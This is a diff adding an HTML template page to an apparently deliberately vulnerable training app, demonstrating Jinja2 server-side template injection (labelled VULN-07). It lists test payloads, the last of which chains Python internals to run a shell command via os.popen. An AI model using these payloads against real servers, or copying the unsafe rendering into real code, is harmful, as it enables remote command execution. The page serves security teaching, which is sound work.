@@ -1,0 +1,25 @@
+{% extends "base.html" %}{% block title %}SSTI{% endblock %}
+{% block content %}
+<div class="card">
+  <h2>💉 Template Injection <span class="vuln">VULN-07: SSTI (Jinja2)</span></h2>
+  <p style="margin-bottom:12px;font-size:12px;color:#8b949e">Input is passed directly to Jinja2 Template() — server-side template injection.</p>
+  <div style="background:#161b22;padding:12px;border-radius:6px;margin-bottom:16px;font-size:12px">
+    <div style="color:#8b949e;margin-bottom:6px">Test payloads:</div>
+    <code style="color:#f80">&#123;&#123;7*7&#125;&#125;</code> → 49<br>
+    <code style="color:#f80">&#123;&#123;config&#125;&#125;</code> → app config<br>
+    <code style="color:#f80">&#123;&#123;''.__class__.__mro__[1].__subclasses__()&#125;&#125;</code> → all classes<br>
+    <code style="color:#f80">&#123;&#123;''.__class__.__mro__[1].__subclasses__()[x].__init__.__globals__['os'].popen('whoami').read()&#125;&#125;</code>
+  </div>
+  <form method="POST">
+    <label>Template input</label>
+    <textarea name="template" rows="3" placeholder="{{ 7*7 }}">{{ request.form.get('template','') }}</textarea>
+    <button class="btn">Render</button>
+  </form>
+</div>
+{% if output is not none %}
+<div class="card">
+  <h2>Output</h2>
+  <pre>{{ output }}</pre>
+</div>
+{% endif %}
+{% endblock %}
